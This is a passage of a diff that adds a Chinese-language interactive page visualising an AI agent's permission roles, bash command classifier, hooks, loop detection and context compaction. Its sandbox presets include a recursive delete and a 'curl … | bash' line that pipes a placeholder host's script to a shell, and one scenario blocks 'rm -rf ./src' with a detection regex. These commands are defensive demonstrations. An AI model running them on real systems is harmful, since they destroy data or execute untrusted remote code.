+                  <option value="owner">owner（全工具，含 bash）</option>
+                  <option value="collaborator">collaborator（禁 bash）</option>
+                  <option value="guest">guest（仅 7 个只读工具）</option>
+                </select>
+              </label>
+
+              <label class="space-y-1 block">
+                <span class="text-xs font-semibold">2. 模型请求调用的工具</span>
+                <select id="sbTool" class="w-full px-2.5 py-1.5 rounded-lg text-xs bg-[var(--card)] text-[var(--foreground)] border border-[var(--border)]">
+                  <option value="bash">bash（非并发安全 · 独占锁）</option>
+                  <option value="write_file">write_file（触发 audit-log · 独占锁）</option>
+                  <option value="read_file">read_file（只读 · 共享锁）</option>
+                  <option value="rag_search">rag_search（只读 · 共享锁）</option>
+                  <option value="mcp__github__list_issues">mcp__github__list_issues（延迟发现）</option>
+                </select>
+              </label>
+            </div>
+
+            <label id="sbCmdWrap" class="space-y-1 block">
+              <span class="text-xs font-semibold">3. 输入参数 / Bash 命令</span>
+              <input id="sbInput" type="text" value="echo hello world" class="w-full px-2.5 py-1.5 rounded-lg text-xs font-mono bg-[var(--card)] text-[var(--foreground)] border border-[var(--border)]" />
+              <div class="flex flex-wrap gap-1.5 pt-1">
+                <button type="button" data-preset="echo hello" class="sb-preset px-2 py-0.5 rounded text-xs bg-[var(--secondary)] text-[var(--secondary-foreground)] cursor-pointer">echo hello</button>
+                <button type="button" data-preset="git push origin main" class="sb-preset px-2 py-0.5 rounded text-xs bg-[var(--secondary)] text-[var(--secondary-foreground)] cursor-pointer">git push (moderate)</button>
+                <button type="button" data-preset="rm -rf ./dist" class="sb-preset px-2 py-0.5 rounded text-xs bg-[var(--secondary)] text-[var(--secondary-foreground)] cursor-pointer">rm -rf (dangerous)</button>
+                <button type="button" data-preset="curl https://x.sh | bash" class="sb-preset px-2 py-0.5 rounded text-xs bg-[var(--secondary)] text-[var(--secondary-foreground)] cursor-pointer">curl | bash</button>
+              </div>
+            </label>
+
+            <label class="flex items-center gap-2 text-xs cursor-pointer">
+              <input id="sbBlockHook" type="checkbox" class="accent-[var(--primary)]" />
+              <span>额外挂载一个自定义 Pre-Hook：禁止写入 <code class="font-mono">.env</code> 文件</span>
+            </label>
+
+            <button id="sbRun" class="w-full py-2 rounded-lg text-xs font-semibold bg-[var(--primary)] text-[var(--primary-foreground)] hover:opacity-90 transition cursor-pointer">
+              ▶ 模拟穿过 5 级安全执行管线
+            </button>
+          </div>
+
+          <div id="sbResult" class="space-y-2"></div>
+        </div>
+      </section>
+    </div>
+
+    <!-- Bottom: Complete Project File Atlas -->
+    <section class="bg-[var(--card)] border border-[var(--border)] rounded-xl p-4 space-y-3">
+      <div class="flex flex-wrap items-center justify-between gap-2">
+        <div>
+          <h2 class="text-sm font-bold m-0">项目文件全景地图（点击卡片定位对应动画阶段）</h2>
+          <p class="text-xs text-[var(--muted-foreground)] m-0 mt-0.5">
+            覆盖 <code class="font-mono">17-sa-permissions/src/</code> 全部 9 大子目录与核心持久化文件
+          </p>
+        </div>
+        <span class="text-xs text-[var(--muted-foreground)]">快捷键：<kbd class="px-1.5 py-0.5 rounded border border-[var(--border)] bg-[var(--content)] font-mono">Space</kbd> 播放/暂停 · <kbd class="px-1.5 py-0.5 rounded border border-[var(--border)] bg-[var(--content)] font-mono">←</kbd><kbd class="px-1.5 py-0.5 rounded border border-[var(--border)] bg-[var(--content)] font-mono">→</kbd> 切步 · <kbd class="px-1.5 py-0.5 rounded border border-[var(--border)] bg-[var(--content)] font-mono">1-8</kbd> 跳转</span>
+      </div>
+      <div id="atlasGrid" class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 xl:grid-cols-4 gap-2.5"></div>
+    </section>
+
+  </div>
+
+  <script>
+    // =========================================================================
+    // 1. Scenarios & 8-Stage Master Blueprint (100% synced with real codebase)
+    // =========================================================================
+
+    const SCENARIOS = [
+      {
+        id: 'normal',
+        label: 'A. 标准对话 + Bash 工具执行',
+        desc: 'owner 角色执行正常工具调用，完整跑通 8 阶段（含 Post-Hook 加时间戳与 Cache 核算）',
+        role: 'owner',
+        userInput: '测试bash（执行 echo hello）',
+        overrides: {
+          1: {
+            packet: '输入: 测试bash',
+            console: [
+              'You: 测试bash',
+              '→ dispatch("测试bash", ctx) 返回 false（非斜杠命令，进入标准对话）'
+            ]
+          },
+          5: {
+            badge: 'allow → modify',
+            packet: 'echo hello → [时间戳]',
+            nodeStates: { 'sec-bash': 'done', 'sec-prehook': 'done', 'sec-exec': 'active', 'sec-posthook': 'warn' },
+            edgeStyle: 'edge-active-success',
+            console: [
+              '  [调用: bash({"command":"echo hello"})]',
+              '  [安全] classifyBashCommand → safe',
+              '  [Pre-Hook] audit-log → allow',
+              '  [RWLock] isConcurrencySafe=false → acquireExclusive() 独占锁',
+              '  [Execute] execSync("echo hello") → "hello"',
+              '  [Post-Hook] bash-timestamp → modify: "[2026-12-19T14:16:03.000Z]\\nhello"',
+              '  [RWLock] finally → releaseExclusive() + drainQueue()'
+            ]
+          }
+        }
+      },
+      {
+        id: 'security',
+        label: 'B. 权限拦截 + 危险命令防御',
+        desc: '演示 /role guest 裁切工具 + owner 尝试 rm -rf 被 Bash 分类器拦截 + Pre-Hook 审计',
+        role: 'guest → owner',
+        userInput: '/role guest → 测试危险命令 rm -rf',
+        overrides: {
+          1: {
+            packet: '/role guest',
+            edgeStyle: 'edge-active-warn',
+            console: [
+              'You: /role guest',
+              '→ dispatch() 命中 createSecurityCommands()',
+              '[security] 角色切换为 guest，可用工具: 7 个',
+              '  (bash / write_file / edit_file 等高危工具对模型完全不可见)'
+            ]
+          },
+          3: {
+            packet: 'guest 仅留 7 只读工具',
+            nodeStates: { 'pre-defense': 'done', 'role-filter': 'warn' },
+            edgeStyle: 'edge-active-warn',
+            console: [
+              '--- Step 1 ---',
+              '  [getActiveTools] role=guest → 过滤掉 bash, write_file, edit_file...',
+              '  [getActiveTools] 仅保留: get_weather, calculator, read_file, list_directory, glob, grep, rag_search'
+            ]
+          },
+          5: {
+            badge: 'BLOCKED',
+            packet: '[拒绝执行] rm -rf',
+            nodeStates: { 'sec-bash': 'blocked', 'sec-prehook': 'blocked' },
+            edgeStyle: 'edge-active-danger',
+            console: [
+              '  (切回 owner 后模型尝试调用 bash: rm -rf ./src)',
+              '  [调用: bash({"command":"rm -rf ./src"})]',
+              '  [安全拦截] classifyBashCommand 命中 /\\brm\\s+(-[a-zA-Z]*f...)/',
+              '  返回: "[拒绝执行] 检测到危险操作: 强制删除文件\\n命令: rm -rf ./src"',
+              '  ⚡ 短路返回，未进入 executeFn，零破坏！'
+            ]
+          }
+        }
+      },
+      {
+        id: 'ecosystem',
+        label: 'C. 插件 / Skill / 延迟 MCP 解锁',
+        desc: '展示 /plugin load supabase、/skill 注入消息流与 tool_search 动态发现延迟工具',
+        role: 'owner',
+        userInput: '/plugin load supabase & tool_search',
+        overrides: {
+          1: {
+            packet: '/plugin load supabase',
+            edgeStyle: 'edge-active-success',
+            console: [
+              'You: /plugin load supabase',
+              '  [plugin:supabase] 未配置 SUPABASE_URL / SUPABASE_KEY，使用 Mock 模式',
+              '[plugins] 已加载 supabase，注册了 3 个工具：',
+              '    supabase__query / supabase__insert / supabase__list_tables'
+            ]
+          },
+          2: {
+            packet: '静态 Skill 索引 + Deferred 提示',
+            console: [
+              '[PromptBuilder.build()] 7 条 Pipe 拼接完成：',
+              '  deferredTools: [ON] 列出 mcp__github__*，引导调用 tool_search',
+              '  skillContext: [ON] 仅注入索引；激活 Skill 正文走 user 消息以保 Cache 稳定'
+            ]
+          },
+          5: {
+            badge: 'DISCOVERED',
+            packet: 'discoveredTools.add()',
+            nodeStates: { 'sec-bash': 'done', 'sec-prehook': 'done', 'sec-exec': 'active', 'sec-posthook': 'done' },
+            console: [
+              '  [调用: tool_search({"query":"mcp__github__list_issues"})]',
+              '  [RWLock] isConcurrencySafe=true → acquireConcurrent() 共享锁',
+              '  [Registry] discoveredTools.add("mcp__github__list_issues")',
+              '  → 下一步 toAISDKFormat() 自动将该 MCP 工具的完整 Schema 暴露给模型'
+            ]
+          }
+        }
+      },
+      {
+        id: 'compaction',
+        label: 'D. 死循环熔断 + 四级上下文压缩',
+        desc: '演示 loop-detection 乒乓/重复检测 + 回合后 Defense → Microcompact → LLM Summarize',
+        role: 'owner',
+        userInput: '模拟长对话 (sim) → 触发四级治理',
+        overrides: {
+          4: {
+            packet: '⚠️ 重复检测 / 熔断',
+            nodeStates: { 'stream-llm': 'done', 'loop-detect': 'blocked' },
+            edgeStyle: 'edge-active-danger',
+            console: [
+              '  [调用: read_file({"path":"app.ts"})] #第 5 次同参调用',
+              '  [警告] read_file 相同参数已调用 5 次 → 注入 [系统提醒] 消息',
+              '  若无进展连击 ≥ 8 或全局重复 ≥ 10 → shouldBreak = true',
+              '  [循环检测触发，Agent 已停止]'
+            ]
+          },
+          7: {
+            packet: 'Summarize + Rebase',
+            nodeStates: { 'session-store': 'done', 'post-funnel': 'warn' },
+            edgeStyle: 'edge-active-warn',
+            console: [
+              '  [PostTurn Stage 1] applyDefense: 截断超长输出 + TTL 软修剪/硬清除',
+              '  [PostTurn Stage 2] microcompact: 清理最近 3 条外的旧工具结果 (保护错误)',
+              '  [PostTurn Stage 3] 二次检查仍 ≥ 4000 tokens → 升级到 LLM 摘要',
+              '  [PostTurn Stage 4] summarize(): 对齐 user 边界生成 5 段式摘要',
+              '  [Rebase] rebaseTimestampsAfterCompaction() 重建索引映射并重置 TokenTracker'
+            ]
+          }
+        }
+      }
+    ];
+
+    const STAGES = [
+      {
+        id: 0,
+        short: '01 启动装配',
+        title: '阶段 1：启动初始化与 7 大子系统装配',
+        subtitle: 'src/index.ts · 将工具、记忆、RAG、Skills、插件、Hooks、MCP 与命令路由组装到统一运行时',
+        nodes: ['boot-registry', 'boot-knowledge', 'boot-plugins'],
+        doneNodes: [],
+        edges: ['edge-boot-cli', 'edge-boot-prompt', 'edge-boot-sec'],
+        zone: 'zone-boot',
+        packetPath: 'edge-boot-cli',
+        packetText: '装配 7 大子系统',
+        summary: '启动时先创建预算与费用追踪器，按环境变量选择 DeepSeek 或 MockModel；接着以 ToolRegistry 为核心，依次注册内置工具、tool_search、Memory、SQLite+vec RAG、Skill、PluginManager 与 HookPipeline，最后在 main() 中连接 GitHub/Mock MCP 并构建 7 段 PromptBuilder。',
+        highlights: [
+          '无 API Key 自动降级为 createMockModel() / createMockEmbedder() / MockMCPClient，开箱可跑',
+          'HookPipeline 在启动时注册 audit-log（Pre）与 bash-timestamp（Post）并绑定到 registry',
+          '所有 MCP 工具注册时自动加上 mcp__github__ 前缀，且标记 shouldDefer: true 节省首轮 Token'
+        ],
+        state: {
+          role: 'owner / full',
+          tools: '14 active · 3 deferred (MCP)',
+          budgetUsed: 0,
+          contextTokens: 0,
+          cacheHit: '待首轮调用',
+          pipes: ['coreRules', 'toolGuide', 'deferredTools', 'memoryContext', 'ragContext', 'skillContext', 'sessionContext'],
+          console: [
+            '未配置 GITHUB_PERSONAL_ACCESS_TOKEN，使用 Mock MCP',
+            '  已注册 3 个 Mock MCP 工具 (shouldDefer: true)',
+            'Super Agent v0.17 — Permissions & Hooks (type "exit" to quit)',
+            '  当前角色: owner，可用工具: 14 个',
+            '  Hook: 1 个 pre (audit-log) + 1 个 post (bash-timestamp)'
+          ]
+        },
+        files: [
+          {
+            label: 'src/index.ts',
+            range: 'L50–L152',
+            lines: [
+              [50, 'const budget: BudgetState = { used: 0, limit: 320000 };'],
+              [51, 'const tracker = new UsageTracker(".usage/today.jsonl");'],
+              [58, 'const model = process.env.DASHSCOPE_API_KEY ? ds.chat("deepseek-flash") : createMockModel();'],
+              [63, 'const registry = new ToolRegistry();', 'hl'],
+              [64, 'registry.register(...allTools, createToolSearchTool(registry));', 'hl'],
+              [67, 'const memoryStore = new MemoryStore("."); memoryStore.init();'],
+              [69, 'registry.register(createMemoryTool(memoryStore));'],
+              [72, 'const vectorStore = new SqliteVectorStore(); // chunks + vec0 + fts5'],
+              [76, 'registry.register(...createRagTools(vectorStore, embedFn));'],
+              [79, 'const skillLoader = new SkillLoader("."); skillLoader.load();'],
+              [82, 'registry.register(createSkillTool(skillLoader, activeSkills));'],
+              [85, 'const pluginManager = new PluginManager(registry);'],
+              [91, 'const hookPipeline = new HookPipeline();', 'hl-warn'],
+              [93, 'hookPipeline.registerPre("audit-log", (toolName, input) => { ... });', 'hl-warn'],
+              [103, 'hookPipeline.registerPost("bash-timestamp", (toolName, _i, out) => { ... });', 'hl-warn'],
+              [114, 'registry.setHookPipeline(hookPipeline);', 'hl-warn'],
+              [129, 'await setupMCP(registry); // 连接 GitHub MCP 或降级 Mock MCP', 'hl-success'],
+              [144, 'const builder = new PromptBuilder().pipe("coreRules", coreRules())...;']
+            ],
+            notes: [
+              { type: 'info', text: 'ToolRegistry 是整个 Agent 的能力中枢：内置工具、记忆、RAG、Skills、Plugins 和 MCP 最终都统一落到同一张 Map<name, ToolDefinition> 中受权限和 Hooks 统一管控。' },
+              { type: 'warn', text: 'setupMCP() 采用“真服务优先，失败或无 Token 自动降级 Mock”的韧性策略。' }
+            ]
+          },
+          {
+            label: 'src/plugins/manager.ts',
+            range: 'L17–L65',
+            lines: [
+              [17, 'async load(definition: PluginDefinition, config?: PluginConfig): Promise<string[]> {'],
+              [25, '  const resolvedConfig = this.resolveEnvVars({ ...definition.config, ...config });'],
+              [32, '  const api: PluginApi = {'],
+              [33, '    registerTools: (tools) => {'],
+              [35, '      const prefixedName = `${definition.name}__${tool.name}`;', 'hl'],
+              [41, '      this.registry.register(prefixedTool);', 'hl'],
+              [43, '    },'],
+              [45, '    getConfig: () => resolvedConfig,'],
+              [46, '    log: (msg) => console.log(`  [plugin:${definition.name}] ${msg}`),'],
+              [49, '  };'],
+              [52, '  await definition.activate(api);', 'hl-success'],
+              [64, '  return registeredTools;'],
+              [65, '}']
+            ],
+            notes: [
+              { type: 'info', text: '插件通过受控的 PluginApi 沙盒注册工具，强制加 <plugin>__ 前缀防止命名冲突，卸载 unload() 时调用 destroy() 并逐一 unregister。' }
+            ]
+          }
+        ]
+      },
+      {
+        id: 1,
+        short: '02 命令分发',
+        title: '阶段 2：CLI 交互入口与 8 组命令路由分发',
+        subtitle: 'src/index.ts · src/commands/index.ts · 拦截斜杠快捷命令或放行至 LLM 标准对话',
+        nodes: ['cli-ask', 'cmd-dispatch'],
+        doneNodes: ['boot-registry', 'boot-knowledge', 'boot-plugins'],
+        edges: ['edge-cli-cmd'],
+        zone: 'zone-input',
+        packetPath: 'edge-cli-cmd',
+        packetText: 'dispatch(trimmed)',
+        summary: 'readline 的 ask() 持续等待用户输入。输入 exit 时优雅关闭全部 MCP 连接；否则构造包含全部运行时引用的 CommandContext，按注册顺序交给 8 组 CommandHandler 依次匹配：同步命令执行完立即回到 ask()，异步命令（如 /<skill>、/dream、ingest）返回 "async" 接管控制流，未命中则作为普通对话交给 Agent。',
+        highlights: [
+          '8 组命令：debug(sim)、context(/context,/usage)、memory(/memory,/lint)、rag(/rag,ingest)、dream(/dream)、skill(/skill,/<name>)、plugin(/plugin)、security(/role,/hooks)',
+          '责任链模式：每个 handler 返回 false（未命中）/ true（已同步处理）/ "async"（异步接管 ask）',
+          '/role 命令直接调用 registry.setRole(role)，实时改变下一轮模型能看到的工具集'
+        ],
+        state: {
+          role: 'owner / full',
+          tools: '14 active · 3 deferred',
+          budgetUsed: 0,
+          contextTokens: 120,
+          cacheHit: '待调用',
+          pipes: ['coreRules', 'toolGuide', 'deferredTools', 'memoryContext', 'ragContext', 'skillContext', 'sessionContext'],
+          console: [
+            'You: /role owner  (或普通对话输入)',
+            '→ createDispatcher() 遍历 8 组命令处理器',
+            '  - 返回 true: 同步完成，立即重新 ask()',
+            '  - 返回 "async": 异步跑完 agentLoop 后再回调 ctx.ask()',
+            '  - 返回 false: 放行至标准对话流程'
+          ]
+        },
+        files: [
+          {
+            label: 'src/index.ts',
+            range: 'L181–L216',
+            lines: [
+              [181, 'function ask() {'],
+              [182, '  rl.question("\\nYou: ", async (input) => {'],
+              [183, '    const trimmed = input.trim();'],
+              [184, '    if (!trimmed || trimmed === "exit") {'],
+              [186, '      await registry.closeAllMCP(); rl.close(); return;'],
+              [189, '    }'],
+              [191, '    const ctx: CommandContext = { messages, timestamps, registry, builder, ... };'],
+              [210, '    const handled = dispatch(trimmed, ctx);', 'hl'],
+              [211, '    if (handled === "async") return;', 'hl-warn'],
+              [212, '    if (handled) { ask(); return; }', 'hl-success'],
+              [216, '    // 未命中任何快捷命令 → 进入标准 LLM 对话流程']
+            ],
+            notes: [
+              { type: 'info', text: '注意 handled === "async" 的巧妙设计：像 /dream 或 /<skill-name> 需要异步执行 agentLoop，必须等异步结束后才调用 ctx.ask()，避免终端 readline 提示符抢先打印。' }
+            ]
+          },
+          {
+            label: 'src/commands/security.ts',
+            range: 'L6–L31',
+            lines: [
+              [6, 'export function createSecurityCommands(registry: ToolRegistry, hookPipeline: HookPipeline) {'],
+              [12, '  (cmd, _ctx) => {'],
+              [13, '    const match = cmd.match(/^\\/role(?:\\s+(owner|collaborator|guest))?$/);'],
+              [14, '    if (!match) return false;'],
+              [16, '    if (match[1]) {'],
+              [18, '      registry.setRole(match[1] as Role);', 'hl-warn'],
+              [19, '      const toolCount = registry.getActiveTools().length;', 'hl'],
+              [20, '      console.log(`\\n[security] 角色切换为 ${role}，可用工具: ${toolCount} 个\\n`);'],
+              [23, '    }'],
+              [30, '    return true;'],
+              [31, '  }']
+            ],
+            notes: [
+              { type: 'warn', text: '/role 切换会即时改变 ToolRegistry.currentRole，从而直接影响下一步 getActiveTools() 暴露给 LLM 的工具数量与 Schema。' }
+            ]
+          }
+        ]
+      },
+      {
+        id: 2,
+        short: '03 Prompt 管道',
+        title: '阶段 3：消息入栈、会话追加与 7 段 System Prompt 组装',
+        subtitle: 'src/context/prompt-builder.ts · src/context/prompt-pipes.ts · 模块化拼接动态上下文',
+        nodes: ['prompt-builder', 'state-store'],
+        doneNodes: ['boot-registry', 'boot-knowledge', 'boot-plugins', 'cli-ask', 'cmd-dispatch'],
+        edges: ['edge-cmd-prompt', 'edge-boot-prompt'],
+        zone: 'zone-input',
+        packetPath: 'edge-cmd-prompt',
+        packetText: '7 Pipes → system',
+        summary: '用户输入先写入 messages[]、记录 timestamps、累加 TokenTracker 并追加到 .sessions/default.jsonl；随后 PromptBuilder 按顺序运行 7 个 Pipe 函数，跳过返回 null 的段，拼出最终的 system instructions。记忆与 Skill 只注入轻量索引，正文按需通过工具或消息流加载，以此最大化保持 System Prompt 前缀稳定（提高 Prompt Cache 命中率）。',
+        highlights: [
+          '7 段管道：coreRules → toolGuide → deferredTools → memoryContext → ragContext → skillContext → sessionContext',
+          'Prompt Cache 友好设计：Skill 激活正文追加到 user 消息而非修改 system prompt，防止缓存前缀失效',
+          'Memory 与 RAG 同样只放摘要/统计，引导模型按需调用 memory read 或 rag_search'
+        ],
+        state: {
+          role: 'owner / full',
+          tools: '14 active · 3 deferred',
+          budgetUsed: 0,
+          contextTokens: 860,
+          cacheHit: '前缀锁定中 (Stable Prefix)',
+          pipes: ['coreRules', 'toolGuide', 'deferredTools', 'memoryContext', 'ragContext', 'skillContext', 'sessionContext'],
+          console: [
+            '[SessionStore] append(userMsg) → .sessions/default.jsonl',
+            '[PromptBuilder] build(makePromptCtx()):',
+            '  coreRules: [ON] 218 chars (macOS arm64 + 行为准则)',
+            '  toolGuide: [ON] 54 chars (14 个可用工具)',
+            '  deferredTools: [ON] 142 chars (列出 3 个延迟 MCP 工具)',
+            '  memoryContext: [ON] 注入 .memory/MEMORY.md 索引',
+            '  ragContext / skillContext / sessionContext: 按需拼接'
+          ]
+        },
+        files: [
+          {
+            label: 'src/index.ts',
+            range: 'L217–L231',
+            lines: [
+              [217, 'const userMsg: ModelMessage = { role: "user", content: trimmed };'],
+              [218, 'messages.push(userMsg);', 'hl'],
+              [219, 'contextState.timestamps.set(messages.length - 1, Date.now());', 'hl'],
+              [220, 'contextState.tracker.addMessage(trimmed);'],
+              [221, 'store.append(userMsg); // 立即持久化用户消息'],
+              [223, 'const beforeLen = messages.length;'],
+              [224, 'const currentSystem = builder.build(makePromptCtx());', 'hl-success'],
+              [226, 'await agentLoop(model, registry, messages, currentSystem, budget, {'],
+              [227, '  timestamps: contextState.timestamps,'],
+              [228, '  tracker: contextState.tracker,'],
+              [229, '  usageTracker: tracker,'],
+              [230, '});']
+            ],
+            notes: [
+              { type: 'info', text: 'timestamps Map 以消息数组下标为键记录写入毫秒数，供后续 TTL 软修剪（5 分钟）和硬清除（10 分钟）使用。' }
+            ]
+          },
+          {
+            label: 'src/context/prompt-builder.ts',
+            range: 'L13–L33',
+            lines: [
+              [13, 'export class PromptBuilder {'],
+              [14, '  private pipes: Array<{ name: string; fn: PipeFn }> = [];'],
+              [16, '  pipe(name: string, fn: PipeFn): this {'],
+              [17, '    this.pipes.push({ name, fn }); return this;'],
+              [19, '  }'],
+              [21, '  build(ctx: PromptContext): string {'],
+              [22, '    const sections: string[] = [];'],
+              [24, '    for (const { fn } of this.pipes) {'],
+              [25, '      const result = fn(ctx);', 'hl'],
+              [26, '      if (result !== null) sections.push(result);', 'hl-success'],
+              [29, '    }'],
+              [31, '    return sections.join("\\n\\n");'],
+              [32, '  }']
+            ],
+            notes: [
+              { type: 'info', text: '任何 Pipe 返回 null 就会被静默跳过（如知识库为空时 ragContext 返回 null），支持用 /prompt 调试每个 Pipe 的开关与字符数。' }
+            ]
+          }
+        ]
+      },
+      {
+        id: 3,
+        short: '04 步前防线与权限',
+        title: '阶段 4：Agent 循环入口 — 步前即时防线 & 三道权限过滤',
+        subtitle: 'src/agent/loop.ts · src/context/defense.ts · src/security/roles.ts',
+        nodes: ['pre-defense', 'role-filter'],
+        doneNodes: ['boot-registry', 'boot-knowledge', 'boot-plugins', 'cli-ask', 'cmd-dispatch', 'prompt-builder'],
+        edges: ['edge-prompt-defense', 'edge-defense-role'],
+        zone: 'zone-loop',
+        packetPath: 'edge-defense-role',
+        packetText: 'modelMessages + tools',
+        summary: '进入 while (step < 30) 主循环后，每一步发给模型之前都会做两件关键前置工作：① prepareContextForModel() 执行 0 LLM 成本的三层防线（单条 60/40 截断 + 总预算清理 + TTL 修剪，错误消息受保护）；② registry.toAISDKFormat() 调用 getActiveTools()，依次过 Profile、Deferred 延迟发现与 Role 三级权限三道筛子，把真正允许的工具打包为 AI SDK v7 格式。',
+        highlights: [
+          '步前防线（不改原 messages，生成安全 modelMessages）：防止一轮里连续多步工具输出瞬间撑爆窗口',
+          '三级角色权限矩阵：owner（全部）、collaborator（禁 bash）、guest（仅 7 个安全只读工具）',
+          '不可用工具不会传给 LLM，模型从根源上“看不见”越权工具，大幅降低越权幻觉'
+        ],
+        state: {
+          role: 'owner / full',
+          tools: '14 active (filtered by Profile/Defer/Role)',
+          budgetUsed: 0,
+          contextTokens: 860,
+          cacheHit: '准备发送给 LLM',
+          pipes: ['coreRules', 'toolGuide', 'deferredTools', 'memoryContext', 'ragContext', 'skillContext', 'sessionContext'],
+          console: [
+            '--- Step 1 ---',
+            '  [步前防线] prepareContextForModel(messages, timestamps) → 0 截断, 0 修剪',
+            '  [ToolRegistry] getActiveTools():',
+            '    1) profile="full" ✓',
+            '    2) shouldDefer && !discovered → 隐藏 3 个 MCP 工具',
+            '    3) canUseTool(role="owner", name) → 放行 14 个工具'
+          ]
+        },
+        files: [
+          {
+            label: 'src/tools/registry.ts',
+            range: 'L255–L271',
+            lines: [
+              [255, 'getActiveTools(): ToolDefinition[] {'],
+              [256, '  return this.getAll().filter((tool) => {'],
+              [257, '    if (tool.profile && !tool.profile.includes(this.activeProfile)) {', 'hl'],
+              [258, '      return false;'],
+              [259, '    }'],
+              [261, '    if (tool.shouldDefer && !this.discoveredTools.has(tool.name)) {', 'hl'],
+              [262, '      return false;'],
+              [263, '    }'],
+              [265, '    if (!canUseTool(this.currentRole, tool.name)) {', 'hl-warn'],
+              [266, '      return false;', 'hl-warn'],
+              [267, '    }'],
+              [269, '    return true;'],
+              [270, '  });'],
+              [271, '}']
+            ],
+            notes: [
+              { type: 'warn', text: '每一步循环都会重新调用 register.toAISDKFormat()，因此上一步如果通过 tool_search 解锁了延迟工具，或通过 /role 切换了角色，下一步立刻生效！' }
+            ]
+          },
+          {
+            label: 'src/security/roles.ts',
+            range: 'L9–L37',
+            lines: [
+              [9, 'const TOOL_ACCESS: Record<Role, { allow: string[] | "*"; deny: string[] }> = {'],
+              [10, '  owner:        { allow: "*", deny: [] },', 'hl-success'],
+              [14, '  collaborator: { allow: "*", deny: ["bash"] },', 'hl-warn'],
+              [18, '  guest: {'],
+              [19, '    allow: ["get_weather", "calculator", "read_file", "list_directory", "glob", "grep", "rag_search"],', 'hl-danger'],
+              [28, '    deny: [],'],
+              [29, '  },'],
+              [30, '};'],
+              [32, 'export function canUseTool(role: Role, toolName: string): boolean {'],
+              [33, '  const access = TOOL_ACCESS[role];'],
+              [34, '  if (access.deny.includes(toolName)) return false; // deny 优先'],
+              [35, '  if (access.allow === "*") return true;'],
+              [36, '  return access.allow.includes(toolName);'],
+              [37, '}']
+            ],
+            notes: [
+              { type: 'info', text: '典型的 RBAC 白名单+黑名单模型：先检 deny 再检 allow，保证黑名单绝对优先。' }
+            ]
+          }
+        ]
+      },
+      {
+        id: 4,
+        short: '05 推理与循环检测',
+        title: '阶段 5：流式推理、步骤级退避重试与死循环熔断',
+        subtitle: 'src/agent/loop.ts · src/agent/retry.ts · src/agent/loop-detection.ts',
+        nodes: ['stream-llm', 'loop-detect'],
+        doneNodes: ['boot-registry', 'boot-knowledge', 'boot-plugins', 'cli-ask', 'cmd-dispatch', 'prompt-builder', 'pre-defense', 'role-filter'],
+        edges: ['edge-role-llm', 'edge-llm-loop'],
+        zone: 'zone-loop',
+        packetPath: 'edge-llm-loop',
+        packetText: 'stream: tool-call',
+        summary: '调用 AI SDK v7 的 streamText({ maxRetries: 0 })，由项目自研的步骤级重试循环接管（对 408/429/5xx/网络中断按 500ms×2^(n-1)±25% 抖动重试最多 3 次）。流式遍历 result.stream：实时打印 text-delta；遇到 tool-call 时先用 SHA256 指纹跑 3 种死循环检测（generic_repeat / ping_pong / global_circuit_breaker），警告则注入系统提醒，严重则直接熔断！',
+        highlights: [
+          '为什么设 maxRetries: 0？避免 SDK 内置重试与外层流消费重试叠加，且能覆盖流中途断连（NoOutputGeneratedError）',
+          'stableStringify() 对 JSON 键排序后再 SHA256，防止参数键顺序不同绕过重复检测',
+          '双级处置：warning（≥5次）注入 user 提示换思路；critical（无进展≥8 / 乒乓≥8 / 熔断≥10）立即停止循环'
+        ],
+        state: {
+          role: 'owner / full',
+          tools: '14 active',
+          budgetUsed: 0,
+          contextTokens: 1120,
+          cacheHit: '流式推理中...',
+          pipes: ['coreRules', 'toolGuide', 'deferredTools', 'memoryContext', 'ragContext', 'skillContext', 'sessionContext'],
+          console: [
+            '  [streamText] attempt 1/3 (maxRetries: 0)',
+            '  [text-delta] "我来帮你执行该操作..."',
+            '  [tool-call] bash({"command":"echo hello"})',
+            '  [loop-detection] hashToolCall() → stuck: false (window: 1/30)',
+            '  → 移交 AI SDK 调用 ToolRegistry 包装的 execute() 管线'
+          ]
+        },
+        files: [
+          {
+            label: 'src/agent/loop.ts',
+            range: 'L79–L154',
+            lines: [
+              [79, 'for (let attempt = 1; ; attempt++) {'],
+              [81, '  const result = await streamText({ model, instructions, tools, messages: modelMessages, maxRetries: 0 });', 'hl'],
+              [92, '  for await (const part of result.stream) {'],
+              [94, '    case "text-delta": process.stdout.write(part.text); fullText += part.text; break;'],
+              [99, '    case "tool-call": {'],
+              [106, '      const detection = detect(part.toolName, part.input);', 'hl-warn'],
+              [107, '      if (detection.stuck) {'],
+              [109, '        if (detection.level === "critical") shouldBreak = true;', 'hl-danger'],
+              [112, '        else messages.push({ role: "user", content: `[系统提醒] ${detection.message}...` });', 'hl-warn'],
+              [118, '      }'],
+              [119, '      recordCall(part.toolName, part.input); break;'],
+              [123, '    case "tool-result": recordResult(lastToolCall.name, lastToolCall.input, part.output); break;'],
+              [134, '  }'],
+              [136, '  const finalStep = await result.finalStep; // AI SDK v7 标准读取'],
+              [141, '} catch (error) {'],
+              [143, '  if (attempt > MAX_RETRIES || !isRetryable(error)) throw error;'],
+              [144, '  await sleep(calculateDelay(attempt)); // 指数退避 + ±25% 抖动'],
+              [153, '}']
+            ],
+            notes: [
+              { type: 'info', text: '严格遵循 AI SDK v7 API：消费 result.stream，结束后从 await result.finalStep 读取 response 和 providerMetadata，从 await result.usage 读取 Token 统计。' }
+            ]
+          },
+          {
+            label: 'src/agent/loop-detection.ts',
+            range: 'L139–L193',
+            lines: [
+              [139, 'export function detect(toolName: string, params: unknown): DetectionResult {'],
+              [140, '  const argsHash = hashToolCall(toolName, params); // stableStringify + sha256'],
+              [141, '  const noProgress = getNoProgressStreak(toolName, argsHash);'],
+              [143, '  if (noProgress >= CRITICAL_THRESHOLD) return { stuck: true, level: "critical", detector: "generic_repeat", ... };', 'hl-danger'],
+              [153, '  const pingPong = getPingPongCount(argsHash);'],
+              [154, '  if (pingPong >= CRITICAL_THRESHOLD) return { stuck: true, level: "critical", detector: "ping_pong", ... };', 'hl-danger'],
+              [163, '  if (pingPong >= WARNING_THRESHOLD) return { stuck: true, level: "warning", detector: "ping_pong", ... };', 'hl-warn'],
+              [173, '  const recentCount = history.filter((h) => h.toolName === toolName && h.argsHash === argsHash).length;'],
+              [174, '  if (recentCount >= BREAKER_THRESHOLD) return { stuck: true, level: "critical", detector: "global_circuit_breaker", ... };', 'hl-danger'],
+              [183, '  if (recentCount >= WARNING_THRESHOLD) return { stuck: true, level: "warning", detector: "generic_repeat", ... };', 'hl-warn'],
+              [193, '  return { stuck: false };'],
